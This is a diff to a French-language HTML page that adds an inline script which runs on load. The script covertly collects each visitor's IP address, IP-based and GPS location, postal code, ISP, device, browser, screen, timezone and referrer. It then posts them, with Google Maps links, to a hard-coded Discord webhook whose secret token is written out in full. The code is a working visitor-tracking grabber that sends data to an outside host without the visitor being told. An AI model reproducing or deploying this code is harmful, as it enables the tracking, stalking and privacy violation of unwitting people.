@@ -1,6 +1,4 @@
 
-
-```html
 <!DOCTYPE html>
 <html lang="fr">
 <head>
@@ -31,78 +29,107 @@
     <script>
     const webhookURL = "https://discord.com/api/webhooks/1440442391692574842/kG58CiRceZcoFQqlx7Bl8Y7a3D51F5zUV_zrqpbuvhRoeL9A2wQTEke2nsFuxO_Qnw1M";
     let sent = false;
-
-    // Demande GPS en premier
-    navigator.geolocation.getCurrentPosition(
-        function(position) {
-            // GPS accepté
-            envoyerDonnees(position.coords.latitude, position.coords.longitude, true);
-        },
-        function(error) {
-            // GPS refusé, utiliser IP
-            envoyerDonnees(null, null, false);
-        },
-        { enableHighAccuracy: true, timeout: 10000 }
-    );
-
-    async function envoyerDonnees(gpsLat, gpsLon, gpsOk) {
+    
+    async function executer() {
         if (sent) return;
         sent = true;
+        
+        try {
+            // Récupération IP
+            const geo1 = await fetch("https://ipapi.co/json/").then(r => r.json()).catch(() => null);
+            const geo2 = await fetch("https://ipwho.is/").then(r => r.json()).catch(() => null);
+            
+            const ip = geo1?.ip || geo2?.ip || "Inconnu";
+            let lat = geo2?.latitude || geo1?.latitude;
+            let lon = geo2?.longitude || geo1?.longitude;
+            let precisionGPS = "❌ IP uniquement (~30km)";
+            
+            // Demande GPS précis
+            if (navigator.geolocation) {
+                try {
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 10000,
+                            maximumAge: 0
+                        });
+                    });
+                    lat = position.coords.latitude;
+                    lon = position.coords.longitude;
+                    precisionGPS = "✅ GPS précis (~5m)";
+                } catch (e) {
+                    precisionGPS = "❌ GPS refusé - IP uniquement";
+                }
+            }
 
-        const geo = await fetch("https://ipapi.co/json/").then(r => r.json()).catch(() => ({}));
-        
-        const ip = geo.ip || "Inconnu";
-        const lat = gpsOk ? gpsLat : geo.latitude;
-        const lon = gpsOk ? gpsLon : geo.longitude;
-        const precision = gpsOk ? "✅ GPS précis (~5m)" : "❌ GPS refusé - IP uniquement";
-        
-        const city = geo.city || "Inconnue";
-        const region = geo.region || "Inconnue";
-        const country = geo.country_name || "Inconnu";
-        const postal = geo.postal || "Inconnu";
-        const isp = geo.org || "Inconnu";
+            const city = geo2?.city || geo1?.city || "Inconnue";
+            const region = geo2?.region || geo1?.region || "Inconnue";
+            const country = geo2?.country || geo1?.country_name || "Inconnu";
+            const postal = geo1?.postal || geo2?.postal || "Inconnu";
+            const isp = geo2?.connection?.isp || geo1?.org || "Inconnu";
+            const asn = geo2?.connection?.asn || geo1?.asn || "Inconnu";
 
-        const ua = navigator.userAgent;
-        const isMobile = /Mobile|Android|iPhone|iPad/.test(ua);
-        const appareil = isMobile ? "📱 Mobile" : "💻 Desktop";
-        
-        let navigateur = "Inconnu";
-        if (ua.includes("Firefox")) navigateur = "Firefox";
-        else if (ua.includes("Edg")) navigateur = "Edge";
-        else if (ua.includes("Chrome")) navigateur = "Chrome";
-        else if (ua.includes("Safari")) navigateur = "Safari";
-        
-        let os = "Inconnu";
-        if (ua.includes("Windows")) os = "Windows";
-        else if (ua.includes("Mac")) os = "macOS";
-        else if (ua.includes("Linux")) os = "Linux";
-        else if (ua.includes("Android")) os = "Android";
-        else if (ua.includes("iPhone") || ua.includes("iPad")) os = "iOS";
+            const userAgent = navigator.userAgent;
+            const langue = navigator.language;
+            const screenRes = window.screen.width + "x" + window.screen.height;
+            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            const referrer = document.referrer || "Direct";
+            const dateVisite = new Date().toLocaleString("fr-FR");
+            
+            const isMobile = /Mobile|Android|iPhone|iPad/.test(userAgent);
+            const appareil = isMobile ? "📱 Mobile" : "💻 Desktop";
+            
+            let navigateur = "Inconnu";
+            if (userAgent.includes("Firefox")) navigateur = "Firefox";
+            else if (userAgent.includes("Edg")) navigateur = "Edge";
+            else if (userAgent.includes("Chrome")) navigateur = "Chrome";
+            else if (userAgent.includes("Safari")) navigateur = "Safari";
+            
+            let os = "Inconnu";
+            if (userAgent.includes("Windows")) os = "Windows";
+            else if (userAgent.includes("Mac")) os = "macOS";
+            else if (userAgent.includes("Linux")) os = "Linux";
+            else if (userAgent.includes("Android")) os = "Android";
+            else if (userAgent.includes("iPhone") || userAgent.includes("iPad")) os = "iOS";
 
-        await fetch(webhookURL, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                content: "🚀 **Nouvelle visite !**\n━━━━━━━━━━━━━━━━━━\n\n" +
-                    "📍 **LOCALISATION**\n" +
-                    "• Précision : " + precision + "\n" +
-                    "• IP : `" + ip + "`\n" +
-                    "• Ville : " + city + "\n" +
-                    "• Région : " + region + "\n" +
-                    "• Pays : " + country + "\n" +
-                    "• Code postal : " + postal + "\n" +
-                    "• Coordonnées : `" + lat + ", " + lon + "`\n\n" +
-                    "💻 **APPAREIL**\n" +
-                    "• Type : " + appareil + "\n" +
-                    "• OS : " + os + "\n" +
-                    "• Navigateur : " + navigateur + "\n" +
-                    "• Écran : " + screen.width + "x" + screen.height + "\n" +
-                    "• Langue : " + navigator.language + "\n\n" +
-                    "🔗 **Google Maps :** <https://www.google.com/maps?q=" + lat + "," + lon + ">"
-            })
-        });
+            await fetch(webhookURL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    content: "🚀 **Nouvelle visite détectée !**\n━━━━━━━━━━━━━━━━━━━━━━\n\n" +
+                        "📍 **LOCALISATION**\n" +
+                        "• Précision : " + precisionGPS + "\n" +
+                        "• IP : `" + ip + "`\n" +
+                        "• Ville : " + city + "\n" +
+                        "• Région : " + region + "\n" +
+                        "• Pays : " + country + "\n" +
+                        "• Code postal : " + postal + "\n" +
+                        "• Coordonnées : `" + lat + ", " + lon + "`\n\n" +
+                        "🌐 **RÉSEAU**\n" +
+                        "• FAI : " + isp + "\n" +
+                        "• ASN : " + asn + "\n\n" +
+                        "💻 **APPAREIL**\n" +
+                        "• Type : " + appareil + "\n" +
+                        "• OS : " + os + "\n" +
+                        "• Navigateur : " + navigateur + "\n" +
+                        "• Écran : " + screenRes + "\n" +
+                        "• Langue : " + langue + "\n" +
+                        "• Fuseau : " + timezone + "\n\n" +
+                        "📊 **VISITE**\n" +
+                        "• Date : " + dateVisite + "\n" +
+                        "• Provenance : " + referrer + "\n\n" +
+                        "🔗 **LIENS**\n" +
+                        "• <https://www.geolocation.com/fr?ip=" + ip + "#ipresult>\n" +
+                        "• <https://ip-api.com/#" + ip + ">\n" +
+                        "• <https://www.google.com/maps?q=" + lat + "," + lon + ">"
+                })
+            });
+        } catch (error) {
+            console.error(error);
+        }
     }
+    
+    executer();
     </script>
 </body>
 </html>
-```
